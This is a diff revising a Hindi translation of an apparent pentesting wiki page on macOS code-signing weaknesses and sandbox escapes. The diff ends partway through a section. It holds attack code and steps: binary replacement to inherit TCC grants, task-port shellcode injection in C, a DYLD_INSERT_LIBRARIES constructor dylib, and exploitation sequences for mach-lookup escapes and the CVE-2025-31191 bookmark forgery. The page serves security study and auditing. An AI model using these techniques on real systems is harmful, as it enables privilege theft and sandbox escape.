@@ -1,34 +1,37 @@
-# macOS Code Signing की कमजोरियाँ और Sandbox Escapes
+# <span class="translation-source-anchor" id="macos-code-signing-weaknesses--sandbox-escapes"></span>macOS कोड साइनिंग की कमज़ोरियाँ और सैंडबॉक्स से बच निकलना
 
 {{#include ../../../banners/hacktricks-training.md}}
 
-## Ad-Hoc Signed Binaries
+## <span class="translation-source-anchor" id="ad-hoc-signed-binaries"></span>एड-हॉक हस्ताक्षरित बाइनरीज़
 
-### <span class="translation-source-anchor" id="basic-information"></span>बुनियादी जानकारी
+### <span class="translation-source-anchor" id="basic-information"></span>मूल जानकारी
 
-**Ad-hoc signing** (`CS_ADHOC`) एक **code signature** बनाता है जिसमें **certificate chain** नहीं होती। यह अभी भी signed code का hash बनाता है, इसलिए validation modification का पता लगा सकता है, लेकिन यह ऐसी developer identity प्रदान नहीं करता जिसे कोई अन्य component authenticate कर सके। Executable को replace करके फिर से sign करने पर एक अलग CodeDirectory/CDHash बनता है।<sup>[[1]](#references)[[4]](#references)</sup>
+**एड-हॉक साइनिंग** (`CS_ADHOC`) एक ऐसा कोड हस्ताक्षर बनाती है जिसमें **कोई प्रमाणपत्र श्रृंखला नहीं** होती। यह फिर भी हस्ताक्षरित कोड का हैश बनाती है, इसलिए सत्यापन से बदलाव का पता चल सकता है, लेकिन यह ऐसी कोई डेवलपर पहचान नहीं देती जिसे कोई अन्य घटक प्रमाणित कर सके। एक्ज़ीक्यूटेबल को बदलकर फिर से हस्ताक्षरित करने पर एक अलग CodeDirectory/CDHash बनता है।<sup>[[1]](#references)[[4]](#references)</sup>
 
-Apple Silicon Macs पर सभी executables के लिए कम-से-कम एक ad-hoc signature आवश्यक होती है। इसका अर्थ है कि आपको कई development tools, Homebrew packages और third-party utilities पर ad-hoc signatures मिलेंगी।
+Apple Silicon वाले Mac पर, सभी एक्ज़ीक्यूटेबल के लिए कम-से-कम एड-हॉक हस्ताक्षर आवश्यक है। इसका अर्थ है कि आपको कई डेवलपमेंट टूल, Homebrew पैकेज और तृतीय-पक्ष यूटिलिटी में एड-हॉक हस्ताक्षर मिलेंगे।
 
-### यह क्यों महत्वपूर्ण है
+### <span class="translation-source-anchor" id="why-this-matters"></span>यह क्यों महत्वपूर्ण है
 
-- **कोई verifiable signer identity नहीं** — केवल path, ad-hoc status या unpinned identifier स्वीकार करने वाले checks यह निर्धारित नहीं कर सकते कि binary किसने बनाई है।
-- **Privileged positions** (FDA, daemons, helpers) में मौजूद third-party ad-hoc binaries high-priority targets होते हैं, जब उनकी file या parent directory writable हो।
-- CDHash, designated-requirement या requirement-backed TCC check replacement को **notice** करते हैं। Path-based policy शायद ऐसा न करे; actual requirement को inspect करें और grant को दोबारा test करें, यह मानकर न चलें कि re-signing के बाद भी वह कायम रहेगा।
+- **सत्यापित की जा सकने वाली हस्ताक्षरकर्ता पहचान नहीं** — केवल पथ, एड-हॉक स्थिति या बिना पिन किए गए पहचानकर्ता को स्वीकार करने वाली जाँच यह स्थापित नहीं कर सकती कि बाइनरी किसने बनाई।
+- **विशेषाधिकार-युक्त स्थानों** (FDA, डेमन, हेल्पर) में मौजूद तृतीय-पक्ष एड-हॉक बाइनरी उच्च-प्राथमिकता वाले लक्ष्य हैं, यदि उनकी फ़ाइल या मूल डायरेक्टरी लिखने योग्य हो।
+- CDHash, designated-requirement या requirement-backed TCC जाँच **बदलाव का पता लगाती है**। पथ-आधारित नीति शायद ऐसा न करे; वास्तविक requirement की जाँच करें और दोबारा परीक्षण करके अनुमति की पुष्टि करें—यह न मानें कि री-साइनिंग के बाद भी अनुमति बनी रहती है।
 
-### Discovery
+### <span class="translation-source-anchor" id="discovery"></span>खोज
+
 ```bash
 # Find ad-hoc signed binaries
 find /usr/local /opt /Applications -type f -perm +111 -exec sh -c '
-flags=$(codesign -dvv "{}" 2>&1 | grep "CodeDirectory flags")
-echo "$flags" | grep -q "adhoc" && echo "AD-HOC: {}"
+  flags=$(codesign -dvv "{}" 2>&1 | grep "CodeDirectory flags")
+  echo "$flags" | grep -q "adhoc" && echo "AD-HOC: {}"
 ' \; 2>/dev/null
 
 # Check a specific binary
 codesign -dv --verbose=4 /path/to/binary 2>&1 | grep -E "Signature|flags|Authority"
 # Ad-hoc shows: "Signature=adhoc" and no Authority lines
 ```
-### Attack: Binary Replacement
+
+### <span class="translation-source-anchor" id="attack-binary-replacement"></span>हमला: बाइनरी बदलना
+
 ```bash
 # If an ad-hoc signed daemon binary is in a writable location:
 # 1. Check the binary's current capabilities
@@ -36,7 +39,7 @@ codesign -d --entitlements - /path/to/target 2>&1
 
 # 2. Note its TCC grants in the database
 sqlite3 ~/Library/Application\ Support/com.apple.TCC/TCC.db \
-"SELECT service, auth_value FROM access WHERE client LIKE '%target%';"
+  "SELECT service, auth_value FROM access WHERE client LIKE '%target%';"
 
 # 3. Replace the binary (if location is writable)
 cp /tmp/malicious-binary /path/to/target
@@ -47,24 +50,26 @@ codesign -s - /path/to/target
 # 5. Relaunch and verify the effective grant. It survives only when the
 #    authorization is path-based (or otherwise does not pin the old CDHash).
 ```
+
 ---
 
-## Debuggable Processes (get-task-allow)
+## <span class="translation-source-anchor" id="debuggable-processes-get-task-allow"></span>डीबग किए जा सकने वाली प्रक्रियाएँ (get-task-allow)
 
-### मूल जानकारी
+### <span class="translation-source-anchor" id="basic-information-1"></span>मूल जानकारी
 
-**`com.apple.security.get-task-allow`** entitlement (या `CS_GET_TASK_ALLOW` flag) किसी authorized debugger को process का task port प्राप्त करने की अनुमति देता है, भले ही Hardened Runtime सामान्यतः इसे रोकता हो। सफल debugger memory पढ़ सकता है, registers modify कर सकता है, code inject कर सकता है और execution को control कर सकता है।<sup>[[3]](#references)</sup>
+**`com.apple.security.get-task-allow`** एंटाइटलमेंट (या `CS_GET_TASK_ALLOW` फ़्लैग) अधिकृत डीबगर को प्रक्रिया का task port प्राप्त करने देता है, भले ही Hardened Runtime आम तौर पर ऐसा होने से रोकता हो। सफल डीबगर मेमोरी पढ़ सकता है, रजिस्टर बदल सकता है, कोड इंजेक्ट कर सकता है और निष्पादन को नियंत्रित कर सकता है।<sup>[[3]](#references)</sup>
 
-यह **केवल development builds** के लिए intended है। हालांकि, कुछ third-party binaries production में इस entitlement के साथ ship होते हैं।
+यह सुविधा **केवल डेवलपमेंट बिल्ड के लिए** है। फिर भी, कुछ तृतीय-पक्ष बाइनरी इस एंटाइटलमेंट के साथ प्रोडक्शन में भेजी जाती हैं।
 
 > [!CAUTION]
-> `get-task-allow` वाली production binary एक मजबूत exploitation primitive है। `taskgated`, caller identity, sandboxing, debugger entitlements और Developer Tools authorization अभी भी यह प्रभावित करते हैं कि कोई particular client task port प्राप्त कर सकता है या नहीं; `lldb`/`debugserver` और intended injector दोनों के साथ test करें। Attachment सफल होने के बाद, injected code target के entitlements, TCC grants और security context के साथ run होता है।
+> प्रोडक्शन बाइनरी में `get-task-allow` होना शोषण के लिए एक शक्तिशाली साधन है। `taskgated`, कॉलर की पहचान, सैंडबॉक्सिंग, डीबगर एंटाइटलमेंट और Developer Tools प्राधिकरण अब भी यह निर्धारित करते हैं कि कोई खास क्लाइंट task port प्राप्त कर सकता है या नहीं; `lldb`/`debugserver` और इच्छित इंजेक्टर—दोनों के साथ परीक्षण करें। अटैचमेंट सफल होने पर, इंजेक्ट किया गया कोड लक्ष्य के एंटाइटलमेंट, TCC अनुमतियों और सुरक्षा संदर्भ के साथ चलता है।
 
-### Discovery
+### <span class="translation-source-anchor" id="discovery-1"></span>खोज
+
 ```bash
 # Find debuggable binaries
 find /Applications /usr/local -type f -perm +111 -exec sh -c '
-codesign -d --entitlements - "{}" 2>&1 | grep -q "get-task-allow.*true" && echo "DEBUGGABLE: {}"
+  codesign -d --entitlements - "{}" 2>&1 | grep -q "get-task-allow.*true" && echo "DEBUGGABLE: {}"
 ' \; 2>/dev/null
 
 # Using the scanner
@@ -75,7 +80,9 @@ JOIN capabilities c ON ec.capability_id = c.id
 WHERE c.name = 'get_task_allow_signature'
 ORDER BY e.privileged DESC;"
 ```
-### Attack: Task Port Injection
+
+### <span class="translation-source-anchor" id="attack-task-port-injection"></span>हमला: Task Port के ज़रिए कोड इंजेक्शन
+
 ```c
 #include <mach/mach.h>
 #include <mach/mach_vm.h>
@@ -85,45 +92,47 @@ mach_port_t task;
 kern_return_t kr = task_for_pid(mach_task_self(), target_pid, &task);
 
 if (kr == KERN_SUCCESS) {
-// Allocate memory in target process
-mach_vm_address_t addr = 0;
-mach_vm_allocate(task, &addr, shellcode_size, VM_FLAGS_ANYWHERE);
-
-// Write shellcode into target
-mach_vm_write(task, addr, (vm_offset_t)shellcode, shellcode_size);
-
-// Make it executable
-mach_vm_protect(task, addr, shellcode_size, FALSE,
-VM_PROT_READ | VM_PROT_EXECUTE);
-
-// Create a remote thread to execute the shellcode
-// The shellcode runs with ALL of the target's entitlements and TCC grants
+    // Allocate memory in target process
+    mach_vm_address_t addr = 0;
+    mach_vm_allocate(task, &addr, shellcode_size, VM_FLAGS_ANYWHERE);
+    
+    // Write shellcode into target
+    mach_vm_write(task, addr, (vm_offset_t)shellcode, shellcode_size);
+    
+    // Make it executable
+    mach_vm_protect(task, addr, shellcode_size, FALSE,
+                    VM_PROT_READ | VM_PROT_EXECUTE);
+    
+    // Create a remote thread to execute the shellcode
+    // The shellcode runs with ALL of the target's entitlements and TCC grants
 }
 ```
+
 ---
 
-## No Library Validation + DYLD Environment
+## <span class="translation-source-anchor" id="no-library-validation--dyld-environment"></span>लाइब्रेरी वैलिडेशन नहीं और DYLD एनवायरनमेंट
 
-### Runtime Library-Validation Clearing
+### <span class="translation-source-anchor" id="runtime-library-validation-clearing"></span>रनटाइम लाइब्रेरी-वैलिडेशन हटाना
 
-Private entitlement **`com.apple.private.security.clear-library-validation`** process launch के समय library validation को disable नहीं करता। इसके बजाय, यह process को runtime पर स्वयं `csops(..., CS_OPS_CLEAR_LV, ...)` call करने की अनुमति देता है। इसके बाद XNU `CS_REQUIRE_LV | CS_FORCED_LV` को clear कर देता है, बशर्ते caller के पास entitlement हो और वह handler की अतिरिक्त checks को पूरा करता हो। परिणामस्वरूप, process library-injection target तभी बन सकता है जब वह उस code path तक पहुंचे जो library validation को clear करता है।<sup>[[4]](#references)[[5]](#references)</sup>
+निजी एंटाइटलमेंट **`com.apple.private.security.clear-library-validation`** प्रोसेस लॉन्च के समय लाइब्रेरी वैलिडेशन को बंद नहीं करता। इसके बजाय, यह प्रोसेस को रनटाइम पर स्वयं `csops(..., CS_OPS_CLEAR_LV, ...)` कॉल करने की अनुमति देता है। इसके बाद XNU `CS_REQUIRE_LV | CS_FORCED_LV` को हटाता है, बशर्ते कॉलर के पास एंटाइटलमेंट हो और वह हैंडलर की अतिरिक्त जाँचों को पूरा करे। नतीजतन, कोई प्रोसेस लाइब्रेरी वैलिडेशन हटाने वाले कोड पाथ तक पहुँचने के बाद ही लाइब्रेरी-इंजेक्शन का व्यवहार्य लक्ष्य बन सकता है।<sup>[[4]](#references)[[5]](#references)</sup>
 
-### The Deadly Combination
+### <span class="translation-source-anchor" id="the-deadly-combination"></span>घातक संयोजन
 
-जब किसी binary में **दोनों** entitlements हों:<sup>[[3]](#references)</sup>
-- `com.apple.security.cs.disable-library-validation` (किसी भी dylib को load करता है)
+जब किसी बाइनरी में **दोनों** हों:<sup>[[3]](#references)</sup>
+- `com.apple.security.cs.disable-library-validation` (कोई भी dylib लोड करता है)
 - `com.apple.security.cs.allow-dyld-environment-variables` (DYLD env vars स्वीकार करता है)
 
-यह code-injection का एक high-value combination है, क्योंकि Hardened Runtime untrusted library और DYLD environment variable दोनों को अनुमति देता है। Launch context अभी भी DYLD variables को scrub कर सकता है (उदाहरण के लिए, protected या privileged execution paths में), इसलिए entitlement pair को unconditional मानने के बजाय exact invocation को verify करें।
+यह कोड-इंजेक्शन का एक बेहद मूल्यवान संयोजन है, क्योंकि Hardened Runtime अविश्वसनीय लाइब्रेरी और DYLD पर्यावरण वैरिएबल—दोनों की अनुमति देता है। लॉन्च संदर्भ फिर भी DYLD वैरिएबल हटाने में सक्षम हो सकता है (उदाहरण के लिए, संरक्षित या विशेषाधिकार-प्राप्त निष्पादन पाथ में), इसलिए एंटाइटलमेंट की इस जोड़ी को बिना शर्त मानने के बजाय सटीक इनवोकेशन की पुष्टि करें।
 
-### Discovery
+### <span class="translation-source-anchor" id="discovery-2"></span>खोज
+
 ```bash
 # Find binaries with the deadly combo
 find /Applications -type f -perm +111 -exec sh -c '
-ents=$(codesign -d --entitlements - "{}" 2>&1)
-echo "$ents" | grep -q "disable-library-validation.*true" && \
-echo "$ents" | grep -q "allow-dyld-environment.*true" && \
-echo "INJECTABLE: {}"
+  ents=$(codesign -d --entitlements - "{}" 2>&1)
+  echo "$ents" | grep -q "disable-library-validation.*true" && \
+  echo "$ents" | grep -q "allow-dyld-environment.*true" && \
+  echo "INJECTABLE: {}"
 ' \; 2>/dev/null
 
 # Using the scanner (both flags)
@@ -132,7 +141,9 @@ SELECT path, privileged, tccPermsStr FROM executables
 WHERE noLibVal = 1 AND allowDyldEnv = 1
 ORDER BY privileged DESC;"
 ```
-### Attack: DYLD_INSERT_LIBRARIES Injection
+
+### <span class="translation-source-anchor" id="attack-dyld_insert_libraries-injection"></span>हमला: DYLD_INSERT_LIBRARIES इंजेक्शन
+
 ```bash
 # 1. Create the injection dylib
 cat > /tmp/inject.c << 'EOF'
@@ -142,19 +153,19 @@ cat > /tmp/inject.c << 'EOF'
 
 __attribute__((constructor))
 void injected(void) {
-// This runs BEFORE main() in the target's process
-// We inherit ALL of the target's:
-// - Entitlements
-// - TCC grants (camera, mic, FDA, etc.)
-// - Sandbox exceptions
-// - Mach port rights
-
-FILE *f = fopen("/tmp/injected_proof.txt", "w");
-fprintf(f, "Running as PID %d with target's privileges\n", getpid());
-fclose(f);
-
-// Example: if target has camera TCC, we can now capture video
-// Example: if target has FDA, we can read any file
+    // This runs BEFORE main() in the target's process
+    // We inherit ALL of the target's:
+    // - Entitlements
+    // - TCC grants (camera, mic, FDA, etc.)
+    // - Sandbox exceptions
+    // - Mach port rights
+    
+    FILE *f = fopen("/tmp/injected_proof.txt", "w");
+    fprintf(f, "Running as PID %d with target's privileges\n", getpid());
+    fclose(f);
+    
+    // Example: if target has camera TCC, we can now capture video
+    // Example: if target has FDA, we can read any file
 }
 EOF
 
@@ -167,61 +178,67 @@ DYLD_INSERT_LIBRARIES=/tmp/inject.dylib /path/to/noLibVal-dyldEnv-binary
 # 4. Verify injection
 cat /tmp/injected_proof.txt
 ```
+
 ---
 
-## Sandbox Temporary Exceptions
+## <span class="translation-source-anchor" id="sandbox-temporary-exceptions"></span>सैंडबॉक्स के अस्थायी अपवाद
 
-### वे Sandbox को कैसे कमजोर करते हैं
+### <span class="translation-source-anchor" id="how-they-weaken-the-sandbox"></span>ये सैंडबॉक्स को कैसे कमज़ोर करते हैं
 
-Sandbox temporary exceptions (`com.apple.security.temporary-exception.*`) App Sandbox में छेद कर देते हैं:<sup>[[2]](#references)</sup>
+सैंडबॉक्स के अस्थायी अपवाद (`com.apple.security.temporary-exception.*`) App Sandbox में छेद कर देते हैं:<sup>[[2]](#references)</sup>
 
-| Exception | यह क्या अनुमति देता है |
+| अपवाद | इससे क्या अनुमति मिलती है |
 |---|---|
-| `temporary-exception.mach-lookup.global-name` | system-wide XPC/Mach services से connect करना |
-| `temporary-exception.files.absolute-path.read-write` | app container के बाहर files को read/write करना |
-| `temporary-exception.iokit-user-client-class` | IOKit user-client connections open करना |
-| `temporary-exception.shared-preference.read-only` | अन्य apps की preferences read करना |
-| `temporary-exception.files.home-relative-path.read-write` | `~` के relative paths तक access करना |
+| `temporary-exception.mach-lookup.global-name` | सिस्टम-व्यापी XPC/Mach सेवाओं से कनेक्ट करें |
+| `temporary-exception.files.absolute-path.read-write` | ऐप कंटेनर के बाहर की फ़ाइलें पढ़ें/लिखें |
+| `temporary-exception.iokit-user-client-class` | IOKit यूज़र-क्लाइंट कनेक्शन खोलें |
+| `temporary-exception.shared-preference.read-only` | अन्य ऐप्स की प्राथमिकताएँ पढ़ें |
+| `temporary-exception.files.home-relative-path.read-write` | `~` के सापेक्ष पाथ तक पहुँचें |
 
-### Mach-Lookup Exceptions = Sandbox Escape Primitive
+### <span class="translation-source-anchor" id="mach-lookup-exceptions--sandbox-escape-primitive"></span>Mach-Lookup अपवाद = सैंडबॉक्स से बच निकलने का साधन
 
-सबसे खतरनाक exception **mach-lookup** है — यह sandboxed app को privileged daemons से communicate करने की अनुमति देता है:
+सबसे खतरनाक अपवाद **mach-lookup** है — यह सैंडबॉक्स किए गए ऐप को विशेषाधिकार-प्राप्त डेमॉन से बात करने देता है:
+
 ```bash
 # Find apps with mach-lookup exceptions
 find /Applications -name "*.app" -exec sh -c '
-binary="$1/Contents/MacOS/$(defaults read "$1/Contents/Info.plist" CFBundleExecutable 2>/dev/null)"
-[ -f "$binary" ] && {
-ents=$(codesign -d --entitlements - "$binary" 2>&1)
-echo "$ents" | grep -q "mach-lookup" && {
-count=$(echo "$ents" | grep -c "mach-lookup")
-echo "[$count exceptions] $(basename "$1")"
-}
-}
+  binary="$1/Contents/MacOS/$(defaults read "$1/Contents/Info.plist" CFBundleExecutable 2>/dev/null)"
+  [ -f "$binary" ] && {
+    ents=$(codesign -d --entitlements - "$binary" 2>&1)
+    echo "$ents" | grep -q "mach-lookup" && {
+      count=$(echo "$ents" | grep -c "mach-lookup")
+      echo "[$count exceptions] $(basename "$1")"
+    }
+  }
 ' _ {} \; 2>/dev/null | sort -rn
 ```
-### आक्रमण: Mach-Lookup के माध्यम से Sandbox Escape
+
+### <span class="translation-source-anchor" id="attack-sandbox-escape-via-mach-lookup"></span>हमला: Mach-Lookup के ज़रिए सैंडबॉक्स से बच निकलना
+
 ```
 1. Compromise sandboxed app (renderer exploit, malicious document, etc.)
 2. Read entitlements to discover mach-lookup exceptions
 3. For each reachable service:
-a. Connect via NSXPCConnection
-b. Discover the service's protocol (class-dump, strings)
-c. Fuzz each exposed method
+   a. Connect via NSXPCConnection
+   b. Discover the service's protocol (class-dump, strings)
+   c. Fuzz each exposed method
 4. Find a vulnerability in a privileged daemon
 5. Exploit → code execution in the daemon's context (outside sandbox)
 ```
+
 ---
 
-## Code-Signing Checks Are Not XPC Client Integrity
+## <span class="translation-source-anchor" id="code-signing-checks-are-not-xpc-client-integrity"></span>कोड-साइनिंग जाँचें XPC क्लाइंट की अखंडता साबित नहीं करतीं
 
-एक XPC service अपने audit token से code-signing state निकालकर और Apple **platform binary** या `CS_REQUIRE_LV`/`CS_FORCED_LV` वाला client स्वीकार करके connection को authenticate कर सकती है। ये tests executable और चुने गए process flags का विवरण देते हैं; वे यह प्रमाणित नहीं करते कि current address space में केवल trusted code मौजूद है। ImageCapture services पर किए गए research से पता चला कि `/bin/ls` जैसा injectable Apple binary `DYLD_INSERT_LIBRARIES` के माध्यम से attacker dylib लोड कर सकता था और फिर platform client के रूप में connect कर सकता था। Library-validation flags की follow-up जाँच को भी bypass कर लिया गया, जिसके बाद Apple ने macOS 15 में service को अपना private authorization entitlement आवश्यक करने के लिए बदल दिया।<sup>[[6]](#references)</sup>
+कोई XPC सेवा अपने ऑडिट टोकन से कोड-साइनिंग की स्थिति निकालकर और Apple के **प्लैटफ़ॉर्म बाइनरी** या `CS_REQUIRE_LV`/`CS_FORCED_LV` वाला क्लाइंट स्वीकार करके कनेक्शन को प्रमाणित कर सकती है। ये जाँचें निष्पादन योग्य फ़ाइल और चुने गए प्रक्रिया फ़्लैग का वर्णन करती हैं; वे यह साबित नहीं करतीं कि मौजूदा एड्रेस स्पेस में केवल विश्वसनीय कोड ही मौजूद है। ImageCapture सेवाओं पर शोध से पता चला कि इंजेक्शन के लिए उपयुक्त Apple बाइनरी, जैसे `/bin/ls`, `DYLD_INSERT_LIBRARIES` के ज़रिए हमलावर की dylib लोड कर सकती है और फिर प्लैटफ़ॉर्म क्लाइंट के रूप में कनेक्ट हो सकती है। लाइब्रेरी-वैलिडेशन फ़्लैग की बाद की जाँच को भी दरकिनार कर दिया गया था। इसके बाद Apple ने macOS 15 में सेवा को अपना निजी प्राधिकरण एंटाइटलमेंट अनिवार्य करने के लिए बदल दिया।<sup>[[6]](#references)</sup>
 
-### Offensive Audit Workflow
+### <span class="translation-source-anchor" id="offensive-audit-workflow"></span>आक्रामक ऑडिट कार्यप्रवाह
 
-1. `listener:shouldAcceptNewConnection:` (या equivalent low-level XPC handler) को reverse करें और केवल `isPlatformBinary`, `kSecCodeInfoFlags`, `CS_PLATFORM_BINARY`, `CS_REQUIRE_LV`, या `CS_FORCED_LV` पर आधारित decisions की पहचान करें।
-2. ऐसे Apple-signed clients की सूची बनाएँ जो protocol के माध्यम से communicate कर सकते हैं, फिर Hardened Runtime और entitlements की जाँच करें। केवल platform signature यह प्रमाण नहीं है कि DYLD injection blocked है।
-3. Candidate को **target macOS build** पर test करें। यदि constructor dylib लोड हो जाती है, तो उसी constructor से service connection बनाएँ, ताकि audit token accepted platform process से संबंधित हो।
-4. प्रत्येक vendor patch को फिर से test करें: उसी authorization decision में कोई अन्य mutable process-status flag जोड़ने से confused-deputy primitive समाप्त नहीं हो सकता।
+1. `listener:shouldAcceptNewConnection:` (या समकक्ष निम्न-स्तरीय XPC हैंडलर) को रिवर्स करें और उन निर्णयों की पहचान करें जो केवल `isPlatformBinary`, `kSecCodeInfoFlags`, `CS_PLATFORM_BINARY`, `CS_REQUIRE_LV` या `CS_FORCED_LV` पर आधारित हैं।
+2. प्रोटोकॉल के साथ संवाद कर सकने वाले Apple-साइन किए गए क्लाइंट की सूची बनाएँ, फिर Hardened Runtime और एंटाइटलमेंट की जाँच करें। केवल प्लैटफ़ॉर्म हस्ताक्षर इस बात का प्रमाण नहीं है कि DYLD इंजेक्शन रोका गया है।
+3. उम्मीदवार को **लक्ष्य macOS बिल्ड** पर परखें। अगर कोई constructor dylib लोड होती है, तो उसी constructor से सेवा का कनेक्शन बनाएँ, ताकि ऑडिट टोकन स्वीकृत प्लैटफ़ॉर्म प्रक्रिया का हो।
+4. विक्रेता के हर पैच को दोबारा परखें: उसी प्राधिकरण निर्णय में एक और परिवर्तनशील प्रक्रिया-स्थिति फ़्लैग जोड़ने से शायद confused-deputy की मूल कमजोरी दूर न हो।
+
 ```bash
 # Static triage of the intended client
 codesign -dv --verbose=4 /bin/ls 2>&1 | grep -E 'flags=|Runtime Version|TeamIdentifier'
@@ -230,73 +247,77 @@ codesign -d --entitlements :- /bin/ls 2>/dev/null | plutil -p -
 # Dynamic check using the constructor dylib created earlier in this page
 DYLD_PRINT_LIBRARIES=1 DYLD_INSERT_LIBRARIES=/tmp/inject.dylib /bin/ls
 ```
+
 > [!NOTE]
-> DYLD behavior, AMFI policy और service-side checks macOS releases के बीच बदलते रहते हैं। पूरी तरह patched host के विरुद्ध विफलता यह सिद्ध नहीं करती कि वही chain vulnerable release पर भी विफल रही।
+> macOS के अलग-अलग रिलीज़ में DYLD का व्यवहार, AMFI नीति और सेवा-पक्ष की जाँचें बदलती रहती हैं। पूरी तरह पैच किए गए होस्ट पर विफलता से यह साबित नहीं होता कि वही हमला कमज़ोर रिलीज़ पर भी विफल हुआ था।
 
 ---
 
-## Security-Scoped Bookmark Forgery (CVE-2025-31191)
+## <span class="translation-source-anchor" id="security-scoped-bookmark-forgery-cve-2025-31191"></span>सुरक्षा-सीमित बुकमार्क की जालसाज़ी (CVE-2025-31191)
 
-Security-scoped bookmarks launches के बीच user की file choice को बनाए रखते हैं। Sandbox extension boot-bound होता है, इसलिए `ScopedBookmarkAgent` इसे validate करता है और एक long-lived HMAC-authenticated bookmark बनाता है; जब app बाद में वह bookmark प्रस्तुत करता है, agent इसे validate करके एक fresh sandbox extension जारी करता है। Signing secret login keychain में stored होता है और bundle identifier का उपयोग करके per-app key derive की जाती है।<sup>[[7]](#references)</sup>
+सुरक्षा-सीमित बुकमार्क, उपयोगकर्ता द्वारा चुनी गई फ़ाइल को अगले लॉन्च तक उपलब्ध रखते हैं। सैंडबॉक्स एक्सटेंशन बूट तक ही मान्य होता है, इसलिए `ScopedBookmarkAgent` इसकी पुष्टि करके लंबे समय तक मान्य HMAC-प्रमाणित बुकमार्क बनाता है; जब ऐप बाद में वह बुकमार्क प्रस्तुत करता है, तो एजेंट उसकी पुष्टि करके नया सैंडबॉक्स एक्सटेंशन जारी करता है। साइनिंग सीक्रेट लॉगिन कीचेन में संग्रहित होता है और बंडल आइडेंटिफ़ायर का उपयोग करके हर ऐप के लिए एक अलग कुंजी निकाली जाती है।<sup>[[7]](#references)</sup>
 
-प्रभावित systems पर, keychain ACL ने untrusted process को `com.apple.scopedbookmarksagent.xpc` secret **read** करने से रोका, लेकिन deletion को नहीं रोका। एक compromised sandboxed app item को known secret और attacker-controlled ACL से replace कर सकती थी, app-specific HMAC key derive कर सकती थी, writable container bookmark plist में entries forge कर सकती थी, और `ScopedBookmarkAgent` से उन्हें file-access extensions में exchange करने के लिए कह सकती थी। इससे security-scoped bookmarks का उपयोग करने वाला कोई भी sandboxed application, किसी अतिरिक्त file-picker interaction के बिना, संभावित arbitrary-file-access sandbox escape बन गया। Apple ने March 31, 2025 के security updates में इस issue को ठीक किया।<sup>[[7]](#references)</sup>
+प्रभावित सिस्टम में, कीचेन ACL किसी अविश्वसनीय प्रक्रिया को `com.apple.scopedbookmarksagent.xpc` सीक्रेट **पढ़ने** से तो रोकता था, लेकिन उसे हटाने से नहीं। कम्प्रोमाइज़ किया गया सैंडबॉक्स ऐप उस आइटम को ज्ञात सीक्रेट और हमलावर-नियंत्रित ACL से बदल सकता था, ऐप-विशिष्ट HMAC कुंजी निकाल सकता था, लिखने योग्य कंटेनर की बुकमार्क plist में एंट्रियाँ जाली बना सकता था और `ScopedBookmarkAgent` से उन्हें फ़ाइल-एक्सेस एक्सटेंशन में बदलने को कह सकता था। इससे सुरक्षा-सीमित बुकमार्क इस्तेमाल करने वाला कोई भी सैंडबॉक्स ऐप, फ़ाइल-पिकर से दोबारा चयन कराए बिना, मनमानी फ़ाइलों तक पहुँच देने वाले सैंडबॉक्स से बच निकलने का संभावित ज़रिया बन गया। Apple ने 31 मार्च, 2025 के सुरक्षा अपडेट में इस समस्या को ठीक किया।<sup>[[7]](#references)</sup>
 
-### Triage और Attack Chain
+### <span class="translation-source-anchor" id="triage-and-attack-chain"></span>प्रारंभिक जाँच और हमले की कड़ी
+
 ```bash
 APP=/Applications/Target.app
 BIN="$APP/Contents/MacOS/$(/usr/libexec/PlistBuddy -c 'Print :CFBundleExecutable' \
-"$APP/Contents/Info.plist")"
+  "$APP/Contents/Info.plist")"
 
 # Identify apps that can persist app- or document-scoped file access
 codesign -d --entitlements :- "$BIN" 2>/dev/null | plutil -p - | \
-grep -E 'com.apple.security.files.bookmarks.(app|document)-scope'
+  grep -E 'com.apple.security.files.bookmarks.(app|document)-scope'
 
 # Locate app-managed bookmark stores; names and schemas are application-specific
 find "$HOME/Library/Containers" -type f \
-\( -iname '*securebookmark*.plist' -o -iname '*securebookmarks*.plist' \) 2>/dev/null
+  \( -iname '*securebookmark*.plist' -o -iname '*securebookmarks*.plist' \) 2>/dev/null
 
 # Inspect metadata for the agent's generic-password item (normally not its secret)
 security find-generic-password -s com.apple.scopedbookmarksagent.xpc
 ```
-किसी vulnerable host पर exploitation sequence यह है:
 
-1. Persistent scoped bookmarks का उपयोग करने वाले sandboxed app के अंदर code execution प्राप्त करें।
-2. Agent के keychain signing item को ज्ञात secret और permissive ACL वाले item से बदलें।
-3. `HMAC-SHA256(key=known_secret, data=bundle_id)` compute करें और app के writable bookmark store में उपयोगी path के लिए bookmark forge करें।
-4. Application के सामान्य bookmark-resolution path को trigger करें, ताकि `ScopedBookmarkAgent` एक sandbox extension लौटाए।
-5. नए file access का उपयोग करके उस user के लिए उपलब्ध out-of-sandbox execution या data target को overwrite करें।
+कमज़ोर होस्ट पर शोषण की प्रक्रिया यह है:
 
-यह एक **patched-version technique** है: इसका उपयोग trust boundary समझने और unpatched systems का assessment करने के लिए करें, न कि current releases के बारे में assumption के रूप में। Current testing के लिए bookmark parsing, identity binding, keychain-item lifecycle और agent के आसपास confused-deputy behavior पर ध्यान दें।
+1. ऐसे सैंडबॉक्स ऐप के भीतर कोड निष्पादन हासिल करें जो स्थायी सुरक्षा-सीमित बुकमार्क इस्तेमाल करता हो।
+2. एजेंट के कीचेन साइनिंग आइटम को किसी ज्ञात सीक्रेट और अनुमतिपूर्ण ACL से बदलें।
+3. `HMAC-SHA256(key=known_secret, data=bundle_id)` की गणना करें और ऐप के लिखने योग्य बुकमार्क स्टोर में किसी उपयोगी पथ के लिए जाली बुकमार्क बनाएँ।
+4. ऐप्लिकेशन के सामान्य बुकमार्क-समाधान पथ को ट्रिगर करें, ताकि `ScopedBookmarkAgent` सैंडबॉक्स एक्सटेंशन लौटाए।
+5. नई फ़ाइल पहुँच का उपयोग करके, उस उपयोगकर्ता के लिए उपलब्ध सैंडबॉक्स से बाहर के किसी निष्पादन या डेटा लक्ष्य को ओवरराइट करें।
+
+यह **पैच किए गए संस्करण की तकनीक** है: इसका उपयोग ट्रस्ट सीमा को समझने और बिना पैच वाले सिस्टम का आकलन करने के लिए करें, न कि वर्तमान रिलीज़ के बारे में कोई धारणा बनाने के लिए। मौजूदा परीक्षण के लिए, बुकमार्क पार्सिंग, पहचान बाइंडिंग, कीचेन आइटम के जीवनचक्र और एजेंट के आसपास कन्फ्यूज़्ड-डिप्टी व्यवहार पर ध्यान दें।
 
 ---
 
-## Private Apple Entitlements
+## <span class="translation-source-anchor" id="private-apple-entitlements"></span>Apple के निजी एंटाइटलमेंट
 
-### ये क्या हैं
